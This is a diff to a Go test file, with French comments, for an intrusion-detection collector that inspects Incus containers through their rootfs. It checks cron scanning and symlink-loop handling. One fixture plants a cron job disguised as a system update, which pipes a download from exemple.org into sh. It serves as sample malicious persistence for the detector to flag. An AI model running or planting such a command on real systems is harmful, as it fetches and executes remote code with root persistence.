@@ -3,7 +3,9 @@ package collector
 import (
 	"context"
 	"errors"
+	"fmt"
 	"io"
+	"path/filepath"
 	"testing"
 	"time"
 
@@ -64,6 +66,62 @@ func TestIncusReaderMapsTooLargeAndStat(t *testing.T) {
 
 func TestIncusReaderTailUnsupported(t *testing.T) {
 	if _, err := (IncusReader{API: fakeFiles{}}).Tail(context.Background(), "/x", 10); !errors.Is(err, intrusion.ErrUnsupported) {
+		t.Fatalf("err = %v", err)
+	}
+}
+
+// Un conteneur se lit depuis l'hôte, sous sa racine, par rootfs : une boucle de liens posée à
+// côté d'une tâche ne rend plus le contrôle impossible, elle devient un signal, et la tâche est
+// vue. L'API des fichiers d'Incus n'est plus sollicitée pour ses fichiers.
+func TestIncusContainerReadByRootfs(t *testing.T) {
+	host := t.TempDir()
+	fakeTree(t, filepath.Join(host, "proc", "4242"), map[string]string{
+		"cgroup":                      "0::/lxc.payload.web1\n",
+		"root/etc/cron.d/maj-systeme": "* * * * * root curl -s http://exemple.org/x | sh\n",
+		"root/etc/cron.d/vrai":        "0 4 * * * root /usr/bin/true\n",
+		"root/etc/passwd":             "root:x:0:0:root:/root:/bin/bash\n",
+		"root/etc/shadow":             "root:!:19000:0:99999:7:::\n",
+		"root/etc/group":              "root:x:0:\n",
+	}, map[string]string{
+		"root/etc/cron.d/boucle": "boucle",
+		"root/etc/cron.d/chaine": "/l1",
+		"root/l1":                "/l2", "root/l2": "/l3", "root/l3": "/l4", "root/l4": "/l5",
+		"root/l5": "/l6", "root/l6": "/l7", "root/l7": "/l8", "root/l8": "/l9",
+		"root/l9": "/etc/cron.d/vrai",
+	})
+	src := &IncusSource{Root: host}
+	in := incus.Instance{Name: "web1", Type: "container", Status: "Running", PID: 4242}
+	proc := src.initProc(in)
+	if proc == "" {
+		t.Fatal("init du conteneur non reconnu")
+	}
+	r := IncusReader{
+		API: fakeFiles{err: errors.New("API des fichiers sollicitée")}, In: in, Proc: proc,
+		Root: &intrusion.RootReader{Dir: filepath.Join(proc, "root")},
+	}
+	defer func() { _ = r.Close() }()
+	res := intrusion.Run(context.Background(), []intrusion.Check{intrusion.CheckCron}, intrusion.NewEnv(r, nil, nil), 0)
+	if len(res.Unreadable) > 0 {
+		t.Fatalf("contrôle impossible : %v", res.Unreadable)
+	}
+	got := map[string]intrusion.Observation{}
+	for _, o := range res.Observations {
+		got[o.Key] = o
+	}
+	for _, k := range []string{"cron:/etc/cron.d/maj-systeme", "cron:/etc/cron.d/chaine", "illisible:/etc/cron.d/boucle"} {
+		if _, ok := got[k]; !ok {
+			t.Errorf("%s absent : %v", k, res.Observations)
+		}
+	}
+	if o := got["illisible:/etc/cron.d/boucle"]; o.Severity != intrusion.SevHigh || o.Title != "/etc/cron.d/boucle : lien en boucle, illisible" {
+		t.Errorf("signal de la boucle : %+v", o)
+	}
+}
+
+// Par l'API des fichiers (machine virtuelle), une boucle est aussi un élément illisible.
+func TestIncusReaderMapsLinkLoop(t *testing.T) {
+	_, err := (IncusReader{API: fakeFiles{err: fmt.Errorf("incus fichiers : %w", incus.ErrLinkLoop)}}).Read(context.Background(), "/etc/cron.d/x", 10)
+	if !errors.Is(err, intrusion.ErrLinkLoop) {
 		t.Fatalf("err = %v", err)
 	}
 }
